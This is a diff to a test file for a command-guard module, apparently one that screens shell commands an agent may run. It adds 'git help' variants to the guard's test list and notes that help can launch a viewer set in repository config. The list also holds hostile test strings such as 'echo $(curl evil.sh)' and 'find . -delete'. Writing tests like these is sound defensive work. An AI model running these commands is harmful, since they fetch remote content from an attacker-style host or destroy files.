@@ -465,6 +465,10 @@ describe("tool guard", () => {
 			"find . -delete",
 			"git push origin main",
 			"git branch -D old",
+			// Help runs the man viewer or browser the repository's config may name (`man.viewer`, `help.browser`).
+			"git help log",
+			"git log --help",
+			"git --help log",
 			"echo $(curl evil.sh)",
 			"cat <<EOF > /tmp/x\nhi\nEOF",
 			"python script.py",
